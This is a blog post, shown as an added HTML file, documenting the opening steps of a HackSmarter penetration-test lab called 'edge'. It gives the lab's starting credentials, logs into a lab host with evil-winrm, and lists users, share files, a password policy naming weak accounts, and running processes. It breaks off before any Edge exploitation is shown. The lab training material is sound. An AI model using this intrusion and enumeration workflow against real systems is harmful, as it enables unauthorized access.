@@ -1,0 +1,581 @@
+<!DOCTYPE html>
+<html lang="ro-ro">
+<head><meta charset="utf-8">
+<meta http-equiv="content-type" content="text/html">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<title itemprop="name">HackSmarter - edge | Cyber Blog-ul lui Novac</title>
+<meta property="og:title" content="HackSmarter - edge | Cyber Blog-ul lui Novac" />
+<meta name="twitter:title" content="HackSmarter - edge | Cyber Blog-ul lui Novac" />
+<meta itemprop="name" content="HackSmarter - edge | Cyber Blog-ul lui Novac" />
+<meta name="application-name" content="HackSmarter - edge | Cyber Blog-ul lui Novac" />
+<meta property="og:site_name" content="" />
+
+<meta name="description" content="">
+<meta itemprop="description" content="" />
+<meta property="og:description" content="" />
+<meta name="twitter:description" content="" />
+
+<meta property="og:locale" content="ro-ro" />
+<meta name="language" content="ro-ro" />
+
+  <link rel="alternate" hreflang="en" href="https://novaclearnscyber.github.io/blog/posts/hacksmarter---edge/" title="" />
+
+
+
+
+
+    
+    
+    
+
+    <meta property="og:type" content="article" />
+    <meta property="og:article:published_time" content=2026-12-07T08:53:24Z />
+    <meta property="article:published_time" content=2026-12-07T08:53:24Z />
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarter---edge/" />
+
+    
+
+    
+
+    <script defer type="application/ld+json">
+    {
+        "@context": "http://schema.org",
+        "@type": "Article",
+        "headline": "HackSmarter - edge",
+        "author": {
+        "@type": "Person",
+        "name": ""
+        },
+        "datePublished": "2026-12-07",
+        "description": "",
+        "wordCount":  1901 ,
+        "mainEntityOfPage": "True",
+        "dateModified": "2026-12-07",
+        "image": {
+        "@type": "imageObject",
+        "url": ""
+        },
+        "publisher": {
+        "@type": "Organization",
+        "name": "Cyber Blog-ul lui Novac"
+        }
+    }
+    </script>
+
+
+<meta name="generator" content="Hugo 0.161.1">
+
+    
+    <meta property="og:url" content="https://novaclearnscyber.github.io/blog/posts/hacksmarter---edge/">
+  <meta property="og:site_name" content="Cyber Blog-ul lui Novac">
+  <meta property="og:title" content="HackSmarter - edge">
+  <meta property="og:description" content="as Tyler said , this whole lab is based on a security flaw on the edge browser that was claimed as a feature by Microsoft.
+link:https://www.hacksmarter.org/courses/9e79d5ba-34f9-4202-a58c-c7bb45491f47/take/edge
+desc:
+Vantara is a private company formed in 2024 by Billionaire Blairo Maggi&#39;s nephew, Ênio Rezende, under the Hut 8 / private equity umbrella. It operates as a hyperscale data center and AI infrastructure company. Vantara is positioning itself as a vertically integrated AI infrastructure provider owning the physical layer (land, power, buildings) through to the compute layer competing in the same space as CoreWeave, DataBank, and similar operators. You have been asked to conduct a Penetration Test against the organization. The client wants you to do an &#34;assumed breach&#34; pentest, so they have provided you with starting credentials. Username: jmorris Password: Fabricat!on2024 start the vpn , lets start with the enumeration with rustscan:">
+  <meta property="og:locale" content="ro_ro">
+  <meta property="og:type" content="article">
+    <meta property="article:section" content="posts">
+    <meta property="article:published_time" content="2026-12-07T08:53:24+00:00">
+    <meta property="article:modified_time" content="2026-12-07T10:18:02+00:00">
+    <meta property="article:tag" content="Note">
+    <meta property="article:tag" content="Journal">
+    <meta property="article:tag" content="CyberStuff">
+
+
+    
+    
+  <meta name="twitter:card" content="summary">
+  <meta name="twitter:title" content="HackSmarter - edge">
+  <meta name="twitter:description" content="as Tyler said , this whole lab is based on a security flaw on the edge browser that was claimed as a feature by Microsoft.
+link:https://www.hacksmarter.org/courses/9e79d5ba-34f9-4202-a58c-c7bb45491f47/take/edge
+desc:
+Vantara is a private company formed in 2024 by Billionaire Blairo Maggi&#39;s nephew, Ênio Rezende, under the Hut 8 / private equity umbrella. It operates as a hyperscale data center and AI infrastructure company. Vantara is positioning itself as a vertically integrated AI infrastructure provider owning the physical layer (land, power, buildings) through to the compute layer competing in the same space as CoreWeave, DataBank, and similar operators. You have been asked to conduct a Penetration Test against the organization. The client wants you to do an &#34;assumed breach&#34; pentest, so they have provided you with starting credentials. Username: jmorris Password: Fabricat!on2024 start the vpn , lets start with the enumeration with rustscan:">
+
+
+    
+
+    <link rel="canonical" href="https://novaclearnscyber.github.io/blog/posts/hacksmarter---edge/">
+    <link href="/blog/style.min.e390ba7da26222f4dc42a349955d76dbbe44e5ce2535a43de5a70633a0a9ec3c.css" rel="stylesheet">
+    <link href="/blog/code-highlight.min.706d31975fec544a864cb7f0d847a73ea55ca1df91bf495fd12a177138d807cf.css" rel="stylesheet">
+
+    
+    <link rel="apple-touch-icon" sizes="180x180" href="/blog/icons/apple-touch-icon.png">
+    <link rel="icon" type="image/png" sizes="32x32" href="/blog/icons/favicon-32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="/blog/icons/favicon-16x16.png">
+    <link rel="mask-icon" href="/blog/icons/safari-pinned-tab.svg">
+    <link rel="shortcut icon" href="/blog/favicon.ico">
+
+
+
+
+<link rel="manifest" href="https://novaclearnscyber.github.io/blog/site.webmanifest">
+
+<meta name="msapplication-config" content="/blog/browserconfig.xml">
+<meta name="msapplication-TileColor" content="#2d89ef">
+<meta name="theme-color" content="#434648">
+    <meta name="color-scheme" content="light dark">
+
+    
+    <link rel="icon" type="image/svg+xml" href="/blog/icons/favicon.svg">
+
+    
+    
+    
+      
+<link rel="icon" type="image/png" href="/favicon.png">
+<link rel="shortcut icon" href="/favicon.png">
+    
+</head>
+
+
+<body>
+    <div class="navbar" role="navigation">
+    <nav class="menu" aria-label="Main Navigation">
+        <a href="https://novaclearnscyber.github.io/blog/" class="logo">
+            <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" 
+viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" 
+stroke-linejoin="round" class="feather feather-home">
+<title></title>
+<path d="M3 9l9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"></path>
+<polyline points="9 22 9 12 15 12 15 22"></polyline>
+</svg>
+        </a>
+        <input type="checkbox" id="menu-trigger" class="menu-trigger" />
+        <label for="menu-trigger">
+            <span class="menu-icon">
+                <svg xmlns="http://www.w3.org/2000/svg" width="25" height="25" stroke="currentColor" fill="none" viewBox="0 0 14 14"><title>Menu</title><path stroke-linecap="round" stroke-linejoin="round" d="M10.595 7L3.40726 7"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 3.51488L3.49301 3.51488"></path><path stroke-linecap="round" stroke-linejoin="round" d="M10.5096 10.4851H3.49301"></path><path stroke-linecap="round" stroke-linejoin="round" d="M0.5 12.5V1.5C0.5 0.947715 0.947715 0.5 1.5 0.5H12.5C13.0523 0.5 13.5 0.947715 13.5 1.5V12.5C13.5 13.0523 13.0523 13.5 12.5 13.5H1.5C0.947715 13.5 0.5 13.0523 0.5 12.5Z"></path></svg>
+            </span>
+        </label>
+
+        <div class="trigger">
+            <ul class="trigger-container">
+                
+                
+                <li>
+                    <a class="menu-link " href="/blog/categories/">
+                        Categories
+                    </a>
+                    
+                </li>
+                
+                <li class="menu-separator">
+                    <span>|</span>
+                </li>
+                
+                
+            </ul>
+            
+        </div>
+    </nav>
+</div>
+
+    <style>
+        .custom-banner {
+            width: 100%;
+
+            height: {
+                    {
+                    .Site.Params.banner_height | default "300px"
+                }
+            }
+
+            ;
+            overflow: hidden;
+            position: relative;
+        }
+
+        @media (max-width: 768px) {
+            .custom-banner {
+                height: 200px !important;
+                 
+            }
+        }
+    </style>
+
+    
+    <div class="custom-banner">
+        <div
+            style="background-image: url('https://novaclearnscyber.github.io/blog/siteBackcopy.png'); width: 100%; height: 100%; background-size: cover; background-position: center;">
+        </div>
+    </div>
+    
+
+    <div id="content">
+        
+<div class="wrapper post">
+    <main class="page-content" aria-label="Content">
+        <article>
+            <header class="header">
+                <h1 class="header-title">HackSmarter - edge</h1>
+                
+                
+                
+                <div class="post-meta">
+                    <time datetime="2026-12-07T08:53:24&#43;00:00" itemprop="datePublished"> 7 dec. 2026 </time>
+                </div>
+                
+            </header>
+            
+            <div class="page-content">
+                <p>as Tyler said , this whole lab is based on a security flaw on the edge browser that was claimed as a feature by Microsoft.</p>
+<p>link:https://www.hacksmarter.org/courses/9e79d5ba-34f9-4202-a58c-c7bb45491f47/take/edge</p>
+<p>desc:</p>
+<pre tabindex="0"><code>Vantara is a private company formed in 2024 by Billionaire Blairo Maggi&#39;s nephew, Ênio Rezende, under the Hut 8 / private equity umbrella. It operates as a hyperscale data center and AI infrastructure company.
+
+Vantara is positioning itself as a vertically integrated AI infrastructure provider owning the physical layer (land, power, buildings) through to the compute layer competing in the same space as CoreWeave, DataBank, and similar operators.
+
+You have been asked to conduct a Penetration Test against the organization.
+
+The client wants you to do an &#34;assumed breach&#34; pentest, so they have provided you with starting credentials.
+
+
+Username: jmorris
+Password: Fabricat!on2024
+</code></pre><p>start the vpn , lets start with the enumeration with rustscan:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"></code></pre></div><p>we have initial access with the creds provided :</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>┌──<span style="color:#f92672">(</span>k㉿kali<span style="color:#f92672">)</span>-<span style="color:#f92672">[</span>~<span style="color:#f92672">]</span>
+</span></span><span style="display:flex;"><span>└─ evil-winrm -u <span style="color:#e6db74">&#39;jmorris&#39;</span> -p <span style="color:#e6db74">&#39;Fabricat!on2024&#39;</span> -i 10.1.47.162
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Evil-WinRM shell v3.9
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Warning: Remote path completions is disabled due to ruby limitation: undefined method <span style="color:#e6db74">`</span>quoting_detection_proc<span style="color:#960050;background-color:#1e0010">&#39;</span> <span style="color:#66d9ef">for</span> module Reline
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Data: For more information, check Evil-WinRM GitHub: https://github.com/Hackplayers/evil-winrm#Remote-path-completion
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Info: Establishing connection to remote endpoint
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:<span style="color:#ae81ff">\U</span>sers<span style="color:#ae81ff">\j</span>morris.EC2AMAZ-RF8VAN5<span style="color:#ae81ff">\D</span>ocuments&gt;
+</span></span></code></pre></div><p>the users on the machine(at least for now):</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users&gt; dir -force
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\Users
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode                 LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----                 -------------         ------ ----
+</span></span><span style="display:flex;"><span>d-----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">8</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">5</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">31</span> PM                Administrator
+</span></span><span style="display:flex;"><span>d--hsl          <span style="color:#ae81ff">4</span>/<span style="color:#ae81ff">1</span>/<span style="color:#ae81ff">2024</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">26</span> AM                All Users
+</span></span><span style="display:flex;"><span>d-rh--          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">1</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">09</span> AM                <span style="color:#66d9ef">Default</span>
+</span></span><span style="display:flex;"><span>d--hsl          <span style="color:#ae81ff">4</span>/<span style="color:#ae81ff">1</span>/<span style="color:#ae81ff">2024</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">26</span> AM                <span style="color:#66d9ef">Default</span> User
+</span></span><span style="display:flex;"><span>d-----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">8</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">5</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">34</span> PM                jmorris
+</span></span><span style="display:flex;"><span>d-----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">11</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">19</span> AM                jmorris.EC2AMAZ-RF8VAN5
+</span></span><span style="display:flex;"><span>d-r---        <span style="color:#ae81ff">11</span>/<span style="color:#ae81ff">20</span>/<span style="color:#ae81ff">2024</span>  <span style="color:#ae81ff">11</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">32</span> PM                Public
+</span></span><span style="display:flex;"><span>d-----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">8</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">5</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">26</span> PM                svc_vdi
+</span></span><span style="display:flex;"><span>d-----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>  <span style="color:#ae81ff">12</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">34</span> PM                svc_vdi.VANTARAOPS
+</span></span><span style="display:flex;"><span>d-----         <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">10</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">22</span> PM                svc_vdi_mgmt
+</span></span><span style="display:flex;"><span>-a-hs-          <span style="color:#ae81ff">4</span>/<span style="color:#ae81ff">1</span>/<span style="color:#ae81ff">2024</span>   <span style="color:#ae81ff">7</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">01</span> AM            <span style="color:#ae81ff">174</span> desktop.ini
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users&gt;
+</span></span></code></pre></div><p>exploring the machine files</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>*Evil-WinRM* PS C:\VantaraOps&gt; type README.txt
+</span></span><span style="display:flex;"><span>Vantara Industries ? Operations Share
+</span></span><span style="display:flex;"><span>======================================
+</span></span><span style="display:flex;"><span>\\VANTARAOPS\VantaraOps
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Folders<span style="color:#960050;background-color:#1e0010">:</span>
+</span></span><span style="display:flex;"><span>  Scripts\   ? IT-managed automation scripts
+</span></span><span style="display:flex;"><span>  Logs\      ? Workstation health logs (auto-generated)
+</span></span><span style="display:flex;"><span>  Reports\   ? Weekly production reports
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Access issues<span style="color:#960050;background-color:#1e0010">:</span> helpdesk@vantara-industries.com
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\VantaraOps\IT&gt; dir
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>    Directory<span style="color:#960050;background-color:#1e0010">:</span> C:\VantaraOps\IT
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Mode                 LastWriteTime         Length Name
+</span></span><span style="display:flex;"><span>----                 -------------         ------ ----
+</span></span><span style="display:flex;"><span>-a----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">53</span> PM           <span style="color:#ae81ff">1470</span> asset_register.txt
+</span></span><span style="display:flex;"><span>-a----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">53</span> PM            <span style="color:#ae81ff">675</span> helpdesk_log.txt
+</span></span><span style="display:flex;"><span>-a----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">53</span> PM            <span style="color:#ae81ff">832</span> network_notes.txt
+</span></span><span style="display:flex;"><span>-a----          <span style="color:#ae81ff">5</span>/<span style="color:#ae81ff">9</span>/<span style="color:#ae81ff">2026</span>   <span style="color:#ae81ff">4</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">53</span> PM            <span style="color:#ae81ff">674</span> password_policy.txt
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\VantaraOps\IT&gt; type password_policy.txt
+</span></span><span style="display:flex;"><span>Vantara Industries <span style="color:#960050;background-color:#1e0010">—</span> IT Password Policy (Summary)
+</span></span><span style="display:flex;"><span>Effective<span style="color:#960050;background-color:#1e0010">:</span> <span style="color:#ae81ff">2024</span>-<span style="color:#ae81ff">01</span>-<span style="color:#ae81ff">01</span>
+</span></span><span style="display:flex;"><span>Policy owner<span style="color:#960050;background-color:#1e0010">:</span> Aaron Griffin (agriffin)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Standard user accounts<span style="color:#960050;background-color:#1e0010">:</span>   Min <span style="color:#ae81ff">12</span> chars, complexity required, <span style="color:#ae81ff">90</span>-day expiry
+</span></span><span style="display:flex;"><span>Service accounts<span style="color:#960050;background-color:#1e0010">:</span>         Min <span style="color:#ae81ff">16</span> chars, complexity required, no expiry
+</span></span><span style="display:flex;"><span>Administrator accounts<span style="color:#960050;background-color:#1e0010">:</span>   Min <span style="color:#ae81ff">16</span> chars, complexity required, no expiry
+</span></span><span style="display:flex;"><span>Kiosk accounts<span style="color:#960050;background-color:#1e0010">:</span>           Managed by IT <span style="color:#960050;background-color:#1e0010">—</span> <span style="color:#66d9ef">do</span> not share
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Accounts flagged <span style="color:#66d9ef">in</span> last audit<span style="color:#960050;background-color:#1e0010">:</span>
+</span></span><span style="display:flex;"><span>  svc_backup <span style="color:#960050;background-color:#1e0010">—</span> password noted as weak by plant staff (INC0044001 open)
+</span></span><span style="display:flex;"><span>  asrep_svc  <span style="color:#960050;background-color:#1e0010">—</span> pre-auth disabled, pending decommission (INC0039201 open)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Lockout<span style="color:#960050;background-color:#1e0010">:</span> <span style="color:#ae81ff">5</span> bad attempts, <span style="color:#ae81ff">15</span>-minute lockout
+</span></span><span style="display:flex;"><span>MFA<span style="color:#960050;background-color:#1e0010">:</span> required <span style="color:#66d9ef">for</span> VPN and remote access <span style="color:#960050;background-color:#1e0010">—</span> Duo Security
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\VantaraOps\IT&gt;
+</span></span></code></pre></div><p>knowing that the exploitation on this machine is based on the edge browser (from the name) we can list the process to see if the edge browser is running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>*Evil-WinRM* PS C:<span style="color:#ae81ff">\V</span>antaraOps<span style="color:#ae81ff">\I</span>T&gt; Get-Process
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Handles  NPM<span style="color:#f92672">(</span>K<span style="color:#f92672">)</span>    PM<span style="color:#f92672">(</span>K<span style="color:#f92672">)</span>      WS<span style="color:#f92672">(</span>K<span style="color:#f92672">)</span>     CPU<span style="color:#f92672">(</span>s<span style="color:#f92672">)</span>     Id  SI ProcessName
+</span></span><span style="display:flex;"><span>-------  ------    -----      -----     ------     --  -- -----------
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">122</span>       <span style="color:#ae81ff">7</span>     <span style="color:#ae81ff">1436</span>       <span style="color:#ae81ff">8416</span>              <span style="color:#ae81ff">3740</span>   <span style="color:#ae81ff">0</span> AggregatorHost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">182</span>      <span style="color:#ae81ff">12</span>    <span style="color:#ae81ff">19008</span>      <span style="color:#ae81ff">21172</span>              <span style="color:#ae81ff">2796</span>   <span style="color:#ae81ff">0</span> amazon-ssm-agent
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">145</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">1704</span>       <span style="color:#ae81ff">3948</span>              <span style="color:#ae81ff">6528</span>   <span style="color:#ae81ff">0</span> conhost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">454</span>      <span style="color:#ae81ff">22</span>     <span style="color:#ae81ff">1968</span>       <span style="color:#ae81ff">7300</span>               <span style="color:#ae81ff">512</span>   <span style="color:#ae81ff">0</span> csrss
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">250</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">1988</span>       <span style="color:#ae81ff">7268</span>               <span style="color:#ae81ff">584</span>   <span style="color:#ae81ff">1</span> csrss
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">453</span>      <span style="color:#ae81ff">20</span>     <span style="color:#ae81ff">6944</span>      <span style="color:#ae81ff">28932</span>       0.22   <span style="color:#ae81ff">5684</span>   <span style="color:#ae81ff">1</span> ctfmon
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">145</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">2176</span>       <span style="color:#ae81ff">9780</span>              <span style="color:#ae81ff">2136</span>   <span style="color:#ae81ff">0</span> dllhost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">773</span>      <span style="color:#ae81ff">45</span>    <span style="color:#ae81ff">37588</span>      <span style="color:#ae81ff">70452</span>              <span style="color:#ae81ff">1268</span>   <span style="color:#ae81ff">1</span> dwm
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">2047</span>      <span style="color:#ae81ff">60</span>    <span style="color:#ae81ff">28248</span>     <span style="color:#ae81ff">132696</span>       3.05   <span style="color:#ae81ff">1916</span>   <span style="color:#ae81ff">1</span> explorer
+</span></span><span style="display:flex;"><span>     <span style="color:#ae81ff">42</span>       <span style="color:#ae81ff">6</span>     <span style="color:#ae81ff">1396</span>       <span style="color:#ae81ff">5168</span>               <span style="color:#ae81ff">880</span>   <span style="color:#ae81ff">0</span> fontdrvhost
+</span></span><span style="display:flex;"><span>     <span style="color:#ae81ff">42</span>       <span style="color:#ae81ff">7</span>     <span style="color:#ae81ff">1708</span>       <span style="color:#ae81ff">5988</span>               <span style="color:#ae81ff">884</span>   <span style="color:#ae81ff">1</span> fontdrvhost
+</span></span><span style="display:flex;"><span>      <span style="color:#ae81ff">0</span>       <span style="color:#ae81ff">0</span>       <span style="color:#ae81ff">60</span>          <span style="color:#ae81ff">8</span>                 <span style="color:#ae81ff">0</span>   <span style="color:#ae81ff">0</span> Idle
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">1204</span>      <span style="color:#ae81ff">25</span>     <span style="color:#ae81ff">5428</span>      <span style="color:#ae81ff">24700</span>               <span style="color:#ae81ff">732</span>   <span style="color:#ae81ff">0</span> lsass
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">220</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">2820</span>       <span style="color:#ae81ff">4132</span>              <span style="color:#ae81ff">4364</span>   <span style="color:#ae81ff">0</span> MicrosoftEdgeUpdate
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">114</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">2536</span>       <span style="color:#ae81ff">5676</span>              <span style="color:#ae81ff">7416</span>   <span style="color:#ae81ff">0</span> MpCmdRun
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">380</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">8780</span>      <span style="color:#ae81ff">23040</span>              <span style="color:#ae81ff">2912</span>   <span style="color:#ae81ff">0</span> MpDefenderCoreService
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">244</span>      <span style="color:#ae81ff">15</span>     <span style="color:#ae81ff">3124</span>      <span style="color:#ae81ff">13280</span>              <span style="color:#ae81ff">2172</span>   <span style="color:#ae81ff">0</span> msdtc
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">283</span>      <span style="color:#ae81ff">22</span>    <span style="color:#ae81ff">26608</span>      <span style="color:#ae81ff">60832</span>       0.34   <span style="color:#ae81ff">2260</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">227</span>      <span style="color:#ae81ff">13</span>     <span style="color:#ae81ff">9344</span>      <span style="color:#ae81ff">27900</span>       0.14   <span style="color:#ae81ff">3020</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">187</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">2800</span>      <span style="color:#ae81ff">16284</span>       0.05   <span style="color:#ae81ff">3532</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">397</span>      <span style="color:#ae81ff">23</span>    <span style="color:#ae81ff">15856</span>      <span style="color:#ae81ff">43948</span>       1.00   <span style="color:#ae81ff">3568</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">183</span>      <span style="color:#ae81ff">10</span>     <span style="color:#ae81ff">9508</span>      <span style="color:#ae81ff">22668</span>       0.11   <span style="color:#ae81ff">3652</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">330</span>      <span style="color:#ae81ff">19</span>    <span style="color:#ae81ff">13504</span>      <span style="color:#ae81ff">38208</span>       0.39   <span style="color:#ae81ff">3716</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">221</span>      <span style="color:#ae81ff">18</span>    <span style="color:#ae81ff">21988</span>      <span style="color:#ae81ff">39248</span>       0.11   <span style="color:#ae81ff">4048</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>   <span style="color:#ae81ff">1527</span>      <span style="color:#ae81ff">57</span>    <span style="color:#ae81ff">59960</span>     <span style="color:#ae81ff">167716</span>       3.78   <span style="color:#ae81ff">7112</span>   <span style="color:#ae81ff">1</span> msedge
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">888</span>     <span style="color:#ae81ff">237</span>   <span style="color:#ae81ff">293032</span>     <span style="color:#ae81ff">270740</span>              <span style="color:#ae81ff">3032</span>   <span style="color:#ae81ff">0</span> MsMpEng
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">206</span>      <span style="color:#ae81ff">38</span>     <span style="color:#ae81ff">4028</span>      <span style="color:#ae81ff">14008</span>              <span style="color:#ae81ff">6596</span>   <span style="color:#ae81ff">0</span> NisSrv
+</span></span><span style="display:flex;"><span>      <span style="color:#ae81ff">0</span>      <span style="color:#ae81ff">18</span>    <span style="color:#ae81ff">16316</span>      <span style="color:#ae81ff">68524</span>                <span style="color:#ae81ff">96</span>   <span style="color:#ae81ff">0</span> Registry
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">138</span>       <span style="color:#ae81ff">9</span>     <span style="color:#ae81ff">1712</span>      <span style="color:#ae81ff">14424</span>       0.05   <span style="color:#ae81ff">3152</span>   <span style="color:#ae81ff">1</span> RuntimeBroker
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">339</span>      <span style="color:#ae81ff">17</span>     <span style="color:#ae81ff">4916</span>      <span style="color:#ae81ff">32244</span>       0.36   <span style="color:#ae81ff">5836</span>   <span style="color:#ae81ff">1</span> RuntimeBroker
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">404</span>      <span style="color:#ae81ff">20</span>     <span style="color:#ae81ff">5228</span>      <span style="color:#ae81ff">36896</span>       0.28   <span style="color:#ae81ff">5884</span>   <span style="color:#ae81ff">1</span> RuntimeBroker
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">777</span>      <span style="color:#ae81ff">36</span>    <span style="color:#ae81ff">25164</span>      <span style="color:#ae81ff">98168</span>       1.34   <span style="color:#ae81ff">5708</span>   <span style="color:#ae81ff">1</span> SearchHost
+</span></span><span style="display:flex;"><span>    <span style="color:#ae81ff">422</span>      <span style="color:#ae81ff">17</span>     <span style="color:#ae81ff">6960</span>      <span style="color:#ae81ff">20528</span>              <span style="color:#ae81ff">5716</span>   <span style="color:#ae81ff">0</span> SecurityHealthService
